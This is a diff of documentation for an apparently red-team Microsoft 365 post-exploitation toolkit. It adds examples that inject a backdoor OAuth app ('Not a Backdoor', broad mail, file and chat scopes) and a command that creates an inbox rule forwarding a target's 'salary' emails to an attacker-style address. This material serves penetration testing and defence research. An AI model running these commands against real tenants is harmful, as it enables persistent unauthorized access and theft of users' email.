@@ -15,11 +15,12 @@ Scope          - Delegated Microsoft Graph permissions to scope to the app. Exam
 op backdoor      - “openid","profile","offline_access","email","User.Read","User.ReadBasic.All","Mail.Read","Mail.Send","Mail.Read.Shared","Mail.Send.Shared","Files.ReadWrite.All","EWS.AccessAsUser.All","ChatMessage.Read","ChatMessage.Send","Chat.ReadWrite","Chat.Create","ChannelMessage.Edit","ChannelMessage.Send","Channel.ReadBasic.All","Presence.Read.All","Team.ReadBasic.All","Team.Create","Sites.Manage.All","Sites.Read.All","Sites.ReadWrite.All","Policy.Read.ConditionalAccess"
 mail reader      - "openid","profile","offline_access","email","User.Read","Mail.Read","Mail.Read.Shared"
 
-—-HARDCODED SCOPE GROUPS THAT DO REQUIRE ADMIN CONSENT—-
-
 ```
 ```PowerShell
 Invoke-InjectOAuthApp -AppName "Win Defend for M365" -ReplyUrl "https://windefend.azurewebsites.net" -scope "openid","Mail.Read","email","profile","offline_access" -Tokens $tokens
+```
+```PowerShell
+Invoke-InjectOAuthApp -AppName "Not a Backdoor" -ReplyUrl "http://localhost:10000" -scope "op backdoor" -Tokens $tokens
 ```
 
 ![Untitled](https://www.blackhillsinfosec.com/wp-content/uploads/2023/10/Untitled-20.png)
@@ -61,7 +62,7 @@ Module to add a member to a group. Both the user and group object IDs are needed
 ```
 --OPTIONS--
 Tokens         - Pass the $tokens global variable after authenticating to this parameter
-GroupId        - The guid of the user ID you are adding the member to
+GroupId        - The object ID of the group you want to modify
 UserId         - The ID of the object that you want to add to the group
 ```
 ```PowerShell
@@ -69,4 +70,19 @@ Invoke-AddGroupMember -Tokens $tokens -groupID e6a413c2-2aa4-4a80-9c16-88c1687f5
 ```
 ![Untitled](https://www.blackhillsinfosec.com/wp-content/uploads/2023/10/Untitled-9-1.png)
 
+
+#### Invoke-CreateInboxForwardingRule
+This module uses the Graph API to create an inbox forwarding rule. It refreshes into a Microsoft Teams client token because this workflow requires the `MailboxSettings.ReadWrite` scope.
+```
+--OPTIONS--
+Tokens            - Pass the $tokens global variable after authenticating to this parameter
+RuleTerm          - The term you want to use as a matching rule for forwarding email
+RuleName          - The name for this rule
+EmailAddressName  - The display name associated with the forwarding address
+EmailAddress      - The email address where matched emails should be forwarded
+UserId            - The user ID for the user where you want to create the inbox rule
+```
+```PowerShell
+Invoke-CreateInboxForwardingRule -Tokens $tokens -RuleTerm "salary" -RuleName "salary" -EmailAddressName "husky" -EmailAddress "someevilemail@whatevs.com" -UserId "targetuser@targettenant.onmicrosoft.com"
+```
 
